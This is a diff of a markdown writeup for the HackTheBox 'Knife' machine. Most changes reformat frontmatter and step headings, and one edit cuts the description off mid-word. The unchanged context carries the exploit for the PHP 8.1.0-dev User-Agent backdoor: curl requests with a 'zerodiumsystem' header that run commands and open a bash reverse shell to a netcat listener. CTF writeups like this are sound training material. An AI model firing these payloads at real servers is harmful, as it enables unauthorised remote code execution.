@@ -1,18 +1,9 @@
 ---
 description: >-
-  Knife HackTheBox Easy Linux machine writeup covering PHP 8.1.0-dev - 'User-Agent' Remote
-  Code Execution (RCE), Abusing Sudoers Privilege (Knife Binary) (Privilege Escalation), with
-  practical enumeration, exploitation, foothold, and privilege escalation notes.
+  Knife HackTheBox Easy Linux machine writeup covering PHP 8.1.0-dev -
+  'User-Agent' Remote Code Execution (RCE), Abusing Sudoers Privilege (Knife
+  Binary) (Privilege Escalation), with practical enumerati
 icon: linux
-tags:
-  - ctf-writeup
-  - hackthebox
-  - hackthebox-machine
-  - linux
-  - easy
-  - knife
-  - penetration-testing
-  - privilege-escalation
 layout:
   width: default
   title:
@@ -31,6 +22,15 @@ layout:
     visible: false
   actions:
     visible: true
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - linux
+  - easy
+  - knife
+  - penetration-testing
+  - privilege-escalation
 ---
 
 # Knife HackTheBox Writeup
@@ -105,8 +105,7 @@ A vulnerability associated with the PHP user agent for this version is identifie
 
 A vulnerability in `User-Agent` allows remote code execution.
 
-1. **Simple command execution**/
-   Send an HTTP request with a modified `User-Agent`:
+1. **Simple command execution**/ Send an HTTP request with a modified `User-Agent`:
 
 ```bash
 curl -s -X GET http://10.10.10.242 -H "User-Agentt: zerodiumsystem('id');"
@@ -116,8 +115,7 @@ Result: The user group `james` appears in the response.
 
 <figure><img src="../../../.gitbook/assets/image (969).png" alt=""><figcaption></figcaption></figure>
 
-2. **Reverse Shell Obtained**/
-   Configure a listener on your machine:
+2. **Reverse Shell Obtained**/ Configure a listener on your machine:
 
 ```bash
 nc -nvlp 443
@@ -131,8 +129,7 @@ curl -s -X GET http://10.10.10.242 -H "User-Agentt: zerodiumsystem('bash -c /"ba
 
 <figure><img src="../../../.gitbook/assets/image (970).png" alt=""><figcaption></figcaption></figure>
 
-3. **Improved shell experience**/
-   Rendre le terminal plus interactif :
+3. **Improved shell experience**/ Rendre le terminal plus interactif :
 
 ```bash
 script /dev/null -c bash
